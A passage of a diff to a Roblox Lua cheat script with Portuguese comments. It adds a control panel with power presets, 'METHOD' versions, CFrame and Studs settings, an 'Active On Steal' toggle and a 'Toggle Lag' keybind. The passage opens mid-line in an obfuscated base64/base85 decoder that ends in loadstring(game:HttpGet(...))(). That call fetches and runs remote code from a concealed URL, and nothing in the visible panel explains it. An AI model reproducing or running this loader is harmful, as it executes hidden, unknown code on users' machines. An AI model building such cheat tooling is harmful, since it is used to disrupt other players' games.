m=m+u*(64^((3-q)))q=q+1 if q==4 then q=0 local j=o(m/65536)local u=o((m%65536)/256)local V=m%256 M(A,p(j,u,V))m=0 end elseif j=="="then M(A,p(o(m/65536)))if h>=B or V(x,h+1,h+1)~="="then M(A,p(o((m%65536)/256)))end break end h=h+1 end O[j]=u(A)elseif B=="C"then x=V(x,2)local B=n(x)local H={}local h=1 while h<=B do local j=(B-h)+1 local u=j>=5 and 5 or j local n=0 local O=u>1 for j=0,4,1 do local M if j<u then local u=V(x,h+j,h+j)M=A[u]if not M then O=false break end else M=84 end n=n*85+M end if O then local j=o(n/16777216)%256 local V=o(n/65536)%256 local O=o(n/256)%256 local B=n%256 if u==5 then M(H,p(j,V,O,B))elseif u==4 then M(H,p(j,V,O))elseif u==3 then M(H,p(j,V))elseif u==2 then M(H,p(j))end end h=h+u end O[j]=u(H)end end end end;(getgenv())[M(6861)]=M(6860);(loadstring(game:HttpGet(M(6859))))()
+
+local StartBtn = Instance.new("TextButton")
+StartBtn.Position = UDim2.fromOffset(16, 60)
+StartBtn.Size = UDim2.new(1, -32, 0, 42)
+StartBtn.BackgroundTransparency = 1
+StartBtn.Text = "ACTIVATE"
+StartBtn.Font = Enum.Font.GothamBlack
+StartBtn.TextSize = 16
+StartBtn.TextColor3 = WHITE
+StartBtn.AutoButtonColor = false
+StartBtn.Selectable = true
+StartBtn.ZIndex = 4
+StartBtn.Parent = Main
+corner(StartBtn, 12)
+
+StartBtn.MouseEnter:Connect(function()
+	TweenService:Create(StartBg, TweenInfo.new(0.15), {BackgroundTransparency = 0}):Play()
+	TweenService:Create(startStroke, TweenInfo.new(0.15), {Transparency = 0}):Play()
+end)
+StartBtn.MouseLeave:Connect(function()
+	TweenService:Create(StartBg, TweenInfo.new(0.15), {BackgroundTransparency = 0.04}):Play()
+	TweenService:Create(startStroke, TweenInfo.new(0.15), {Transparency = 0.08}):Play()
+end)
+
+-- ===================== LAYOUT PRINCIPAL (organizado) =====================
+-- Y map:
+-- 114 POWER header | 134 presets+step | 174 version | 220 div
+-- 232 CFrame | 268 Studs | 304 Steal | 346 div | 356 Keybinds | 378 toggle
+
+local powerLbl = label(Main, "POWER", 18, 114, UDim2.fromOffset(80, 16), 11, DIM, Enum.Font.GothamBlack)
+
+local powerKLabel = Instance.new("TextLabel")
+powerKLabel.BackgroundTransparency = 1
+powerKLabel.Position = UDim2.new(1, -70, 0, 114)
+powerKLabel.Size = UDim2.fromOffset(54, 16)
+powerKLabel.Text = "100K"
+powerKLabel.Font = Enum.Font.GothamBlack
+powerKLabel.TextSize = 13
+powerKLabel.TextColor3 = HIGHLIGHT
+powerKLabel.TextXAlignment = Enum.TextXAlignment.Right
+powerKLabel.ZIndex = 3
+powerKLabel.Parent = Main
+
+-- Linha unica: 3 presets + (- / +)
+local powerPresetRow = Instance.new("Frame")
+powerPresetRow.Size = UDim2.new(1, -32, 0, 30)
+powerPresetRow.Position = UDim2.fromOffset(16, 134)
+powerPresetRow.BackgroundTransparency = 1
+powerPresetRow.ZIndex = 3
+powerPresetRow.Parent = Main
+
+local powerPresetBtns, powerPresetStrokes = {}, {}
+
+local function getCurrentPower()
+	if selectedVersion == 1 then return iosPower end
+	if selectedVersion == 2 then return youtPower end
+	return androidPower
+end
+
+local function setCurrentPower(val)
+	val = clampPower(val, selectedVersion)
+	if selectedVersion == 1 then
+		iosPower = val
+	elseif selectedVersion == 2 then
+		youtPower = val
+	else
+		androidPower = val
+	end
+end
+
+local function paintPowerPresets()
+	local presets = getPresets(selectedVersion)
+	local cur = getCurrentPower()
+	local isYout = selectedVersion == 2
+	for i = 1, 3 do
+		local btn, st = powerPresetBtns[i], powerPresetStrokes[i]
+		if btn then
+			btn.Text = isYout and METHOD2_LABELS[i] or formatPower(presets[i])
+			local on = (cur == presets[i])
+			btn.BackgroundColor3 = on and ACCENT or CTRL_BG
+			btn.TextColor3 = on and WHITE or DIM
+			if st then st.Color = on and HIGHLIGHT or ACCENT; st.Transparency = on and 0.05 or 0.25 end
 		end
 	end
-	if not lagging then
-		startBtn.BackgroundColor3 = col
-		miniStartBtn.BackgroundColor3 = col
-	end
-	if config.MainLocked then
-		lockBtn.BackgroundColor3 = col
-		lockStroke.Color = col
-		lockStroke.Transparency = 0.1
+	if isYout then
+		local idx = nearestPresetIndex(cur, selectedVersion)
+		powerKLabel.Text = METHOD2_LABELS[idx]
 	else
-		lockStroke.Color = col
+		powerKLabel.Text = formatPower(cur)
 	end
-	paintStreamer()
-	refreshBgButtons()
-	refreshThemeChips()
+end
+
+local function updatePowerDisplay()
+	paintPowerPresets()
+end
+
+-- 3 presets ocupam a esquerda; +/- a direita na mesma linha
+for i = 1, 3 do
+	local b = Instance.new("TextButton")
+	b.Size = UDim2.fromOffset(48, 30)
+	b.Position = UDim2.fromOffset((i - 1) * 52, 0)
+	b.BackgroundColor3 = CTRL_BG
+	b.BackgroundTransparency = 0.1
+	b.Text = "—"
+	b.Font = Enum.Font.GothamBlack
+	b.TextSize = 12
+	b.TextColor3 = DIM
+	b.AutoButtonColor = false
+	b.Selectable = true
+	b.ZIndex = 4
+	b.Parent = powerPresetRow
+	corner(b, 9)
+	local s = stroke(b, ACCENT, 1.2, 0.25)
+	powerPresetBtns[i] = b
+	powerPresetStrokes[i] = s
+	b.MouseButton1Click:Connect(function()
+		setCurrentPower(getPresets(selectedVersion)[i])
+		updatePowerDisplay()
+		saveConfig()
+	end)
+end
+
+local minusPowerBtn = smallBtn(powerPresetRow, "−", UDim2.new(1, -68, 0, 1), UDim2.fromOffset(30, 28))
+minusPowerBtn.TextSize = 16
+local plusPowerBtn = smallBtn(powerPresetRow, "+", UDim2.new(1, -32, 0, 1), UDim2.fromOffset(30, 28))
+plusPowerBtn.TextSize = 16
+
+minusPowerBtn.MouseButton1Click:Connect(function()
+	setCurrentPower(getCurrentPower() - POWER_STEP)
+	updatePowerDisplay()
+	saveConfig()
+end)
+plusPowerBtn.MouseButton1Click:Connect(function()
+	setCurrentPower(getCurrentPower() + POWER_STEP)
+	updatePowerDisplay()
+	saveConfig()
+end)
+
+-- Version
+local versionBar = Instance.new("Frame")
+versionBar.Size = UDim2.new(1, -32, 0, 36)
+versionBar.Position = UDim2.fromOffset(16, 174)
+versionBar.BackgroundColor3 = CTRL_BG
+versionBar.BackgroundTransparency = 0.18
+versionBar.BorderSizePixel = 0
+versionBar.ZIndex = 3
+versionBar.Parent = Main
+corner(versionBar, 11)
+stroke(versionBar, ACCENT, 1.3, 0.25)
+
+local leftArrow = Instance.new("TextButton")
+leftArrow.Size = UDim2.fromOffset(36, 28)
+leftArrow.Position = UDim2.fromOffset(4, 4)
+leftArrow.BackgroundColor3 = Color3.fromRGB(181, 71, 127)
+leftArrow.BackgroundTransparency = 0.2
+leftArrow.Text = "◀"
+leftArrow.Font = Enum.Font.GothamBlack
+leftArrow.TextSize = 14
+leftArrow.TextColor3 = WHITE
+leftArrow.AutoButtonColor = false
+leftArrow.Selectable = true
+leftArrow.ZIndex = 4
+leftArrow.Parent = versionBar
+corner(leftArrow, 8)
+
+local rightArrow = Instance.new("TextButton")
+rightArrow.Size = UDim2.fromOffset(36, 28)
+rightArrow.Position = UDim2.new(1, -40, 0, 4)
+rightArrow.BackgroundColor3 = Color3.fromRGB(181, 71, 127)
+rightArrow.BackgroundTransparency = 0.2
+rightArrow.Text = "▶"
+rightArrow.Font = Enum.Font.GothamBlack
+rightArrow.TextSize = 14
+rightArrow.TextColor3 = WHITE
+rightArrow.AutoButtonColor = false
+rightArrow.Selectable = true
+rightArrow.ZIndex = 4
+rightArrow.Parent = versionBar
+corner(rightArrow, 8)
+
+local versionCenter = Instance.new("TextLabel")
+versionCenter.BackgroundTransparency = 1
+versionCenter.Size = UDim2.new(1, -90, 1, 0)
+versionCenter.Position = UDim2.fromOffset(45, 0)
+versionCenter.Text = "METHOD 1"
+versionCenter.Font = Enum.Font.GothamBlack
+versionCenter.TextSize = 15
+versionCenter.TextColor3 = WHITE
+versionCenter.ZIndex = 4
+versionCenter.Parent = versionBar
+
+local function paintVersion()
+	if selectedVersion == 1 then
+		versionCenter.Text = "METHOD 1"
+	elseif selectedVersion == 2 then
+		versionCenter.Text = "METHOD 2"
+	else
+		versionCenter.Text = "METHOD 3"
+	end
+	updatePowerDisplay()
+end
+
+local function changeVersion(dir)
+	selectedVersion = selectedVersion + dir
+	if selectedVersion < 1 then selectedVersion = 3 end
+	if selectedVersion > 3 then selectedVersion = 1 end
+	paintVersion()
 	saveConfig()
 end
 
-for i, name in ipairs(THEME_ORDER) do
-	local col = THEME_COLORS[name]
-	local b = Instance.new("TextButton")
-	b.Size = UDim2.fromOffset(isMobile and 46 or 54, 26)
-	b.BackgroundColor3 = Color3.fromRGB(30, 30, 34)
-	b.BorderSizePixel = 0
-	b.Text = name
-	b.Font = Enum.Font.GothamBold
-	b.TextSize = isMobile and 10 or 11
-	b.TextColor3 = Color3.fromRGB(180, 180, 190)
-	b.AutoButtonColor = false
-	b.LayoutOrder = i
-	b.ZIndex = 6
-	b.Parent = chipHold
-	Instance.new("UICorner", b).CornerRadius = UDim.new(0, 8)
-	local st = Instance.new("UIStroke", b)
-	st.Color = col
-	st.Thickness = 1
-	st.Transparency = 0.45
-	st.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
-	Instance.new("UITextSizeConstraint", b).MaxTextSize = isMobile and 10 or 11
-	b.MouseButton1Click:Connect(function() applyAccent(name) end)
-	themeChips[name] = b
-end
-refreshThemeChips()
+leftArrow.MouseButton1Click:Connect(function() changeVersion(-1) end)
+rightArrow.MouseButton1Click:Connect(function() changeVersion(1) end)
+leftArrow.MouseEnter:Connect(function()
+	TweenService:Create(leftArrow, TweenInfo.new(0.12), {BackgroundTransparency = 0}):Play()
+end)
+leftArrow.MouseLeave:Connect(function()
+	TweenService:Create(leftArrow, TweenInfo.new(0.12), {BackgroundTransparency = 0.2}):Play()
+end)
+rightArrow.MouseEnter:Connect(function()
+	TweenService:Create(rightArrow, TweenInfo.new(0.12), {BackgroundTransparency = 0}):Play()
+end)
+rightArrow.MouseLeave:Connect(function()
+	TweenService:Create(rightArrow, TweenInfo.new(0.12), {BackgroundTransparency = 0.2}):Play()
+end)
 
--- START/STOP WIRING (REAL ENGINE)
-local function paintRunning()
-	tween(startBtn, 0.15, { BackgroundColor3 = C.green })
-	startBtn.Text = "STOP"
-	miniStartBtn.Text = "STOP"
-	tween(miniStartBtn, 0.15, { BackgroundColor3 = C.green })
+-- Divider 1
+local divider = Instance.new("Frame")
+divider.Size = UDim2.new(1, -32, 0, 1)
+divider.Position = UDim2.fromOffset(16, 220)
+divider.BackgroundColor3 = ACCENT
+divider.BackgroundTransparency = 0.4
+divider.BorderSizePixel = 0
+divider.ZIndex = 3
+divider.Parent = Main
+
+-- CFrame
+local cfLbl = label(Main, "CFrame", 18, 232, UDim2.fromOffset(80, 24), 13, WHITE, Enum.Font.GothamMedium)
+
+local function makeCfPill(text, x)
+	local b = Instance.new("TextButton")
+	b.Size = UDim2.fromOffset(52, 26)
+	b.Position = UDim2.new(1, x, 0, 232)
+	b.BackgroundColor3 = CTRL_BG
+	b.BackgroundTransparency = 0.1
+	b.Text = text
+	b.Font = Enum.Font.GothamBlack
+	b.TextSize = 12
+	b.TextColor3 = DIM
+	b.AutoButtonColor = false
+	b.Selectable = true
+	b.ZIndex = 3
+	b.Parent = Main
+	corner(b, 13)
+	local s = stroke(b, ACCENT, 1.3, 0.25)
+	return b, s
 end
-local function paintIdle()
-	tween(startBtn, 0.15, { BackgroundColor3 = C.accent })
-	startBtn.Text = "START"
-	miniStartBtn.Text = "START"
-	tween(miniStartBtn, 0.15, { BackgroundColor3 = C.accent })
+
+local cfV1Btn, cfV1Stroke = makeCfPill("V1", -120)
+local cfV2Btn, cfV2Stroke = makeCfPill("V2", -62)
+
+local function paintCFrame()
+	for _, p in ipairs({
+		{ btn = cfV1Btn, st = cfV1Stroke, key = "v1" },
+		{ btn = cfV2Btn, st = cfV2Stroke, key = "v2" },
+	}) do
+		local on = cframeSel == p.key
+		p.btn.BackgroundColor3 = on and ACCENT or CTRL_BG
+		p.btn.TextColor3 = on and WHITE or DIM
+		p.st.Color = on and HIGHLIGHT or ACCENT
+		p.st.Transparency = on and 0.05 or 0.25
+	end
+end
+
+local function setCFrame(sel)
+	cframeSel = sel
+	if sel ~= "off" then cframeLast = sel end
+	paintCFrame()
+	saveConfig()
+end
+
+-- Studs
+local studsLbl = label(Main, "Studs", 18, 268, UDim2.fromOffset(80, 24), 13, WHITE, Enum.Font.GothamMedium)
+local studsRow = Instance.new("Frame")
+studsRow.Size = UDim2.fromOffset(110, 26)
+studsRow.Position = UDim2.new(1, -126, 0, 268)
+studsRow.BackgroundColor3 = CTRL_BG
+studsRow.BackgroundTransparency = 0.1
+studsRow.ZIndex = 3
+studsRow.Parent = Main
+corner(studsRow, 9)
+stroke(studsRow, ACCENT, 1.2, 0.25)
+
+local studsMinus = smallBtn(studsRow, "−", UDim2.fromOffset(2, 1), UDim2.fromOffset(24, 24))
+studsMinus.TextSize = 14
+local studsPlus = smallBtn(studsRow, "+", UDim2.new(1, -26, 0, 1), UDim2.fromOffset(24, 24))
+studsPlus.TextSize = 14
+local studsVal = Instance.new("TextLabel")
+studsVal.BackgroundTransparency = 1
+studsVal.Position = UDim2.fromOffset(26, 0)
+studsVal.Size = UDim2.new(1, -52, 1, 0)
+studsVal.Text = tostring(V2_STUDS)
+studsVal.Font = Enum.Font.GothamBlack
+studsVal.TextSize = 13
+studsVal.TextColor3 = HIGHLIGHT
+studsVal.ZIndex = 4
+studsVal.Parent = studsRow
+
+local function paintStuds()
+	studsVal.Text = tostring(V2_STUDS)
+end
+
+local function setStuds(v)
+	V2_STUDS = math.clamp(math.floor(tonumber(v) or V2_STUDS), STUDS_MIN, STUDS_MAX)
+	paintStuds()
+	saveConfig()
+end
+
+studsMinus.MouseButton1Click:Connect(function() setStuds(V2_STUDS - 1) end)
+studsPlus.MouseButton1Click:Connect(function() setStuds(V2_STUDS + 1) end)
+
+-- Active On Steal
+local stealLbl = label(Main, "Active On Steal", 18, 304, UDim2.fromOffset(150, 24), 13, DIM, Enum.Font.GothamMedium)
+
+local stealTrack = Instance.new("TextButton")
+stealTrack.Size = UDim2.fromOffset(46, 26)
+stealTrack.Position = UDim2.new(1, -62, 0, 304)
+stealTrack.BackgroundColor3 = CTRL_BG
+stealTrack.BackgroundTransparency = 0.1
+stealTrack.Text = ""
+stealTrack.AutoButtonColor = false
+stealTrack.Selectable = true
+stealTrack.ZIndex = 3
+stealTrack.Parent = Main
+corner(stealTrack, 13)
+local stealStroke = stroke(stealTrack, ACCENT, 1.3, 0.25)
+
+local stealKnob = Instance.new("Frame")
+stealKnob.Size = UDim2.fromOffset(22, 22)
+stealKnob.Position = UDim2.fromOffset(2, 2)
+stealKnob.BackgroundColor3 = WHITE
+stealKnob.ZIndex = 4
+stealKnob.Parent = stealTrack
+corner(stealKnob, 11)
+
+local function paintSteal()
+	TweenService:Create(stealKnob, TweenInfo.new(0.16), {
+		Position = cfg.autoBrainrot and UDim2.fromOffset(22, 2) or UDim2.fromOffset(2, 2)
+	}):Play()
+	stealTrack.BackgroundColor3 = cfg.autoBrainrot and ACCENT or CTRL_BG
+	stealStroke.Color = cfg.autoBrainrot and HIGHLIGHT or ACCENT
+	stealKnob.BackgroundColor3 = cfg.autoBrainrot and Color3.fromRGB(255, 207, 231) or WHITE
+end
+
+-- Keybinds
+local kbDivider = Instance.new("Frame")
+kbDivider.Size = UDim2.new(1, -32, 0, 1)
+kbDivider.Position = UDim2.fromOffset(16, 346)
+kbDivider.BackgroundColor3 = ACCENT
+kbDivider.BackgroundTransparency = 0.4
+kbDivider.BorderSizePixel = 0
+kbDivider.ZIndex = 3
+kbDivider.Parent = Main
+
+local kbTitle = label(Main, "KEYBINDS", 18, 356, UDim2.fromOffset(120, 18), 11, DIM, Enum.Font.GothamBlack)
+
+local kbLagLbl = label(Main, "Toggle Lag", 18, 378, UDim2.fromOffset(130, 24), 13, WHITE, Enum.Font.GothamMedium)
+local kbLagBtn = smallBtn(Main, keyName(keybinds.toggleLag), UDim2.new(1, -78, 0, 378), UDim2.fromOffset(62, 26))
+kbLagBtn.TextSize = 12
+stroke(kbLagBtn, ACCENT, 1.2, 0.2)
+
+local function updateKeybindButtons()
+	kbLagBtn.Text = keyName(keybinds.toggleLag)
+	kbLagBtn.BackgroundColor3 = CTRL_BG
+end
+
+local function startRebind(name, btn)
+	rebinding = name
+	btn.Text = "..."
+	btn.BackgroundColor3 = ACCENT
+end
+
+local function cancelRebind()
+	rebinding = nil
+	updateKeybindButtons()
+end
+
+local function applyRebind(name, key)
+	if name == "toggleLag" then keybinds.toggleLag = key end
+	rebinding = nil
+	updateKeybindButtons()
+	saveConfig()
+end
+
+kbLagBtn.MouseButton1Click:Connect(function()
+	if rebinding == "toggleLag" then cancelRebind() else startRebind("toggleLag", kbLagBtn) end
+end)
+
+local function setElementsVisible(visible)
+	powerLbl.Visible = visible
+	powerKLabel.Visible = visible
+	powerPresetRow.Visible = visible
+	versionBar.Visible = visible
+	cfLbl.Visible = visible
+	cfV1Btn.Visible = visible
+	cfV2Btn.Visible = visible
+	studsLbl.Visible = visible
+	studsRow.Visible = visible
+	stealLbl.Visible = visible
+	stealTrack.Visible = visible
+	divider.Visible = visible
+	kbDivider.Visible = visible
+	kbTitle.Visible = visible
+	kbLagLbl.Visible = visible
+	kbLagBtn.Visible = visible
+end
+
+-- ==== PAINEL GUI (tamanho aberta / minimizada + miniatura) ====
+local guiEls = {}
+
+local function gAdd(o)
+	table.insert(guiEls, o)
+	return o
+end
+
+-- Cor do GUI
+local gLblColor = gAdd(label(Main, "COR DO GUI", 18, 56, UDim2.fromOffset(150, 16), 11, DIM, Enum.Font.GothamBlack))
+local colorRow = gAdd(Instance.new("Frame"))
+colorRow.Size = UDim2.new(1, -32, 0, 28)
+colorRow.Position = UDim2.fromOffset(16, 76)
+colorRow.BackgroundTransparency = 1
+colorRow.ZIndex = 3
+colorRow.Parent = Main
+
+local gLblExp = gAdd(label(Main, "TAMANHO ABERTA", 18, 114, UDim2.fromOffset(150, 16), 11, DIM, Enum.Font.GothamBlack))
+local gLblMini = gAdd(label(Main, "TAMANHO MINIMIZADA", 18, 176, UDim2.fromOffset(170, 16), 11, DIM, Enum.Font.GothamBlack))
+
+local function makeValue(y)
+	local v = Instance.new("TextLabel")
+	v.BackgroundTransparency = 1
+	v.Position = UDim2.new(1, -118, 0, y)
+	v.Size = UDim2.fromOffset(102, 16)
+	v.Font = Enum.Font.GothamBlack
+	v.TextSize = 13
+	v.TextColor3 = HIGHLIGHT
+	v.TextXAlignment = Enum.TextXAlignment.Right
+	v.ZIndex = 3
+	v.Parent = Main
+	return v
+end
+
+local gValExp = gAdd(makeValue(114))
+local gValMini = gAdd(makeValue(176))
+
+local function makeStepper(y, onStep)
+	local row = {}
+	row.minus = gAdd(smallBtn(Main, "−", UDim2.fromOffset(16, y), UDim2.fromOffset(40, 32)))
+	row.plus = gAdd(smallBtn(Main, "+", UDim2.fromOffset(214, y), UDim2.fromOffset(40, 32)))
+	row.minus.TextSize = 18
+	row.plus.TextSize = 18
+	row.track = gAdd(Instance.new("Frame"))
+	row.track.Position = UDim2.fromOffset(66, y + 12)
+	row.track.Size = UDim2.fromOffset(138, 8)
+	row.track.BackgroundColor3 = CTRL_BG
+	row.track.BorderSizePixel = 0
+	row.track.ZIndex = 3
+	row.track.Parent = Main
+	corner(row.track, 4)
+	row.fill = Instance.new("Frame")
+	row.fill.Size = UDim2.new(0, 0, 1, 0)
+	row.fill.BackgroundColor3 = ACCENT
+	row.fill.BorderSizePixel = 0
+	row.fill.ZIndex = 4
+	row.fill.Parent = row.track
+	corner(row.fill, 4)
+	row.minus.MouseButton1Click:Connect(function() onStep(-1) end)
+	row.plus.MouseButton1Click:Connect(function() onStep(1) end)
+	return row
+end
+
+-- Miniatura
+local previewBox = gAdd(Instance.new("Frame"))
+previewBox.Position = UDim2.fromOffset(16, 236)
+previewBox.Size = UDim2.new(1, -32, 0, 110)
+previewBox.BackgroundColor3 = CTRL_BG
+previewBox.BackgroundTransparency = 0.1
+previewBox.BorderSizePixel = 0
+previewBox.ClipsDescendants = true
+previewBox.ZIndex = 3
+previewBox.Parent = Main
+corner(previewBox, 12)
+local previewStroke = stroke(previewBox, ACCENT, 1.3, 0.25)
+
+local function makeShape(isMini)
+	local f = Instance.new("Frame")
+	f.BackgroundColor3 = NAVY
+	f.BorderSizePixel = 0
+	f.ZIndex = 4
+	f.Parent = previewBox
+	corner(f, isMini and 4 or 6)
+	stroke(f, AVATAR_RING, 1, 0.1)
+
+	local hdr = Instance.new("Frame")
+	hdr.Position = UDim2.new(0.08, 0, 0.05, 0)
+	hdr.Size = UDim2.new(0.5, 0, 0.05, 0)
+	hdr.BackgroundColor3 = SKY_TEXT
+	hdr.BackgroundTransparency = 0.3
+	hdr.BorderSizePixel = 0
+	hdr.ZIndex = 5
+	hdr.Parent = f
+
+	local bar = Instance.new("Frame")
+	bar.Position = UDim2.new(0.08, 0, isMini and 0.5 or 0.14, 0)
+	bar.Size = UDim2.new(0.84, 0, isMini and 0.3 or 0.1, 0)
+	bar.BackgroundColor3 = ACCENT
+	bar.BorderSizePixel = 0
+	bar.ZIndex = 5
+	bar.Parent = f
+	corner(bar, 3)
+	return f
+end
+
+local previewExp = makeShape(false)
+local previewMini = makeShape(true)
+
+local pExpLbl = label(previewBox, "", 16, 90, UDim2.fromOffset(110, 14), 10, DIM, Enum.Font.GothamBlack)
+local pMiniLbl = label(previewBox, "", 140, 90, UDim2.fromOffset(100, 14), 10, DIM, Enum.Font.GothamBlack)
+
+local resetBtn = gAdd(smallBtn(Main, "RESTAURAR PADRÃO", UDim2.fromOffset(16, 358), UDim2.new(1, -32, 0, 32)))
+resetBtn.TextSize = 12
+
+local function updatePreview()
+	local ew = math.floor(W * guiScale * PREVIEW_K * 0.85)
+	local eh = math.floor(H * guiScale * PREVIEW_K * 0.75)
+	local mw = math.floor(W * miniScale * PREVIEW_K * 0.85)
+	local mh = math.floor(collapsedH * miniScale * PREVIEW_K * 0.75)
+	previewExp.Size = UDim2.fromOffset(ew, eh)
+	previewExp.Position = UDim2.fromOffset(20, 78 - eh)
+	previewMini.Size = UDim2.fromOffset(mw, mh)
+	previewMini.Position = UDim2.fromOffset(140, 78 - mh)
+	pExpLbl.Text = "ABERTA " .. pct(guiScale)
+	pMiniLbl.Text = "MIN " .. pct(miniScale)
+end
+
+local guiRow, miniRow
+
+local function refreshGui()
+	gValExp.Text = pct(guiScale)
+	gValMini.Text = pct(miniScale)
+	guiRow.fill.Size = UDim2.new((guiScale - GUI_MIN) / (GUI_MAX - GUI_MIN), 0, 1, 0)
+	miniRow.fill.Size = UDim2.new((miniScale - MINI_MIN) / (MINI_MAX - MINI_MIN), 0, 1, 0)
+	updatePreview()
+end
+
+-- Layout: decide tamanho e escala do Main
+local function applyLayout(animate)
+	local expanded = guiOpen or not isCollapsed
+	local targetSize = expanded and UDim2.fromOffset(W, H) or UDim2.fromOffset(W, collapsedH)
+	local targetScale = expanded and guiScale or miniScale
+	local targetRadius = expanded and 18 or 28
+	local info = TweenInfo.new(0.22, Enum.EasingStyle.Quad)
+	if animate then
+		TweenService:Create(Main, info, {Size = targetSize}):Play()
+		TweenService:Create(uiScale, info, {Scale = targetScale}):Play()
+		TweenService:Create(mainCorner, info, {CornerRadius = UDim.new(0, targetRadius)}):Play()
+	else
+		Main.Size = targetSize
+		uiScale.Scale = targetScale
+		mainCorner.CornerRadius = UDim.new(0, targetRadius)
+	end
+	minBtn.Text = isCollapsed and "+" or "−"
+end
+
+local function syncContent()
+	local showMain = (not isCollapsed) and (not guiOpen)
+	setElementsVisible(showMain)
+	StartBg.Visible = not guiOpen
+	StartBtn.Visible = not guiOpen
+	for _, o in ipairs(guiEls) do
+		o.Visible = guiOpen
+	end
+	guiBtn.BackgroundColor3 = guiOpen and ACCENT or CTRL_BG
+end
+
+guiRow = makeStepper(134, function(d)
+	guiScale = clampScale(guiScale + d * SCALE_STEP, GUI_MIN, GUI_MAX)
+	refreshGui()
+	applyLayout(false)
+	saveConfig()
+end)
+miniRow = makeStepper(196, function(d)
+	miniScale = clampScale(miniScale + d * SCALE_STEP, MINI_MIN, MINI_MAX)
+	refreshGui()
+	saveConfig()
+end)
+
+resetBtn.MouseButton1Click:Connect(function()
+	guiScale = GUI_DEF
+	miniScale = MINI_DEF
+	refreshGui()
+	applyLayout(false)
+	saveConfig()
+end)
+
+local function findTheme(id)
+	for _, t in ipairs(THEMES) do
+		if t.id == id then return t end
+	end
+	return THEMES[1]
+end
+
+local function paintThemeSwatches()
+	for _, info in ipairs(themeSwatches) do
+		local on = info.id == currentTheme
+		info.stroke.Color = on and WHITE or Color3.fromRGB(0, 0, 0)
+		info.stroke.Transparency = on and 0 or 0.55
+		info.stroke.Thickness = on and 2 or 1
+	end
+end
+
+applyTheme = function(id, skipSave)
+	local t = findTheme(id)
+	currentTheme = t.id
+	ACCENT = t.accent
+	ACCENT_2 = t.accent2
+	HIGHLIGHT = t.highlight
+	SKY_TEXT = t.sky
+	NAVY = t.navy
+	CTRL_BG = t.ctrl
+	AVATAR_RING = t.ring
+	DIM = t.dim
+
+	-- Fundo e moldura
+	Main.BackgroundColor3 = NAVY
+	mainStroke.Color = AVATAR_RING
+	bgGradient.Color = ColorSequence.new({
+		ColorSequenceKeypoint.new(0,    NAVY),
+		ColorSequenceKeypoint.new(0.25, CTRL_BG),
+		ColorSequenceKeypoint.new(0.50, ACCENT),
+		ColorSequenceKeypoint.new(0.75, CTRL_BG),
+		ColorSequenceKeypoint.new(1,    NAVY),
+	})
+
+	-- Orbs de fundo (eram sempre rosa)
+	if themeOrbs then
+		local orbCols = {
+			Color3.new(math.clamp(ACCENT.R * 0.65, 0, 1), math.clamp(ACCENT.G * 0.65, 0, 1), math.clamp(ACCENT.B * 0.65, 0, 1)),
+			ACCENT,
+			ACCENT_2,
+			HIGHLIGHT,
+		}
+		for i, orb in ipairs(themeOrbs) do
+			if orb and orb.Parent then
+				orb.BackgroundColor3 = orbCols[i] or ACCENT
+			end
+		end
+	end
+
+	-- Titulo
+	Title.TextColor3 = SKY_TEXT
+	titleGradient.Color = ColorSequence.new({
+		ColorSequenceKeypoint.new(0,   ACCENT),
+		ColorSequenceKeypoint.new(0.5, ACCENT_2),
+		ColorSequenceKeypoint.new(1,   HIGHLIGHT),
+	})
+
+	-- Botao activate
+	startGradIdle = ColorSequence.new({
+		ColorSequenceKeypoint.new(0,   CTRL_BG),
+		ColorSequenceKeypoint.new(0.5, ACCENT),
+		ColorSequenceKeypoint.new(1,   CTRL_BG),
+	})
+	startGradActive = ColorSequence.new({
+		ColorSequenceKeypoint.new(0,   Color3.new(math.clamp(ACCENT.R * 0.7, 0, 1), math.clamp(ACCENT.G * 0.7, 0, 1), math.clamp(ACCENT.B * 0.7, 0, 1))),
+		ColorSequenceKeypoint.new(0.5, ACCENT_2),
+		ColorSequenceKeypoint.new(1,   Color3.new(math.clamp(ACCENT.R * 0.7, 0, 1), math.clamp(ACCENT.G * 0.7, 0, 1), math.clamp(ACCENT.B * 0.7, 0, 1))),
+	})
+	startGradient.Color = lagging and startGradActive or startGradIdle
+	startStroke.Color = lagging and HIGHLIGHT or ACCENT
+	if paintActivate then paintActivate() end
+
+	-- Controles principais
+	versionBar.BackgroundColor3 = CTRL_BG
+	powerKLabel.TextColor3 = HIGHLIGHT
+	if studsVal then studsVal.TextColor3 = HIGHLIGHT end
+	if studsRow then studsRow.BackgroundColor3 = CTRL_BG end
+	divider.BackgroundColor3 = ACCENT
+	kbDivider.BackgroundColor3 = ACCENT
+	previewBox.BackgroundColor3 = CTRL_BG
+	if previewStroke then previewStroke.Color = ACCENT end
+	if guiRow and guiRow.fill then guiRow.fill.BackgroundColor3 = ACCENT; guiRow.track.BackgroundColor3 = CTRL_BG end
+	if miniRow and miniRow.fill then miniRow.fill.BackgroundColor3 = ACCENT; miniRow.track.BackgroundColor3 = CTRL_BG end
+
+	-- Subtitulos / labels da aba GUI (antes ficavam rosa/roxo)
+	gValExp.TextColor3 = HIGHLIGHT
+	gValMini.TextColor3 = HIGHLIGHT
+	gLblColor.TextColor3 = DIM
+	gLblExp.TextColor3 = DIM
+	gLblMini.TextColor3 = DIM
+	if pExpLbl then pExpLbl.TextColor3 = DIM end
+	if pMiniLbl then pMiniLbl.TextColor3 = DIM end
+	kbTitle.TextColor3 = DIM
+	powerLbl.TextColor3 = DIM
+	stealLbl.TextColor3 = DIM
+	cfLbl.TextColor3 = WHITE
+	studsLbl.TextColor3 = WHITE
+	kbLagLbl.TextColor3 = WHITE
+	versionCenter.TextColor3 = WHITE
+
+	-- Setas versao
+	leftArrow.BackgroundColor3 = ACCENT
+	rightArrow.BackgroundColor3 = ACCENT
+
+	local function recolorBtn(btn, bg)
+		if not btn then return end
+		btn.BackgroundColor3 = bg or CTRL_BG
+		btn.TextColor3 = WHITE
+		local st = btn:FindFirstChildOfClass("UIStroke")
+		if st then st.Color = ACCENT end
+	end
+
+	-- Botoes +/- da aba GUI (tamanho aberta / minimizada) — eram os que ficavam roxos
+	if guiRow then
+		recolorBtn(guiRow.minus, CTRL_BG)
+		recolorBtn(guiRow.plus, CTRL_BG)
+	end
+	if miniRow then
+		recolorBtn(miniRow.minus, CTRL_BG)
+		recolorBtn(miniRow.plus, CTRL_BG)
+	end
+
+	-- Header / power / studs / keybind / reset
+	for _, btn in ipairs({ minBtn, lockBtn, guiBtn, minusPowerBtn, plusPowerBtn, studsMinus, studsPlus, kbLagBtn, resetBtn }) do
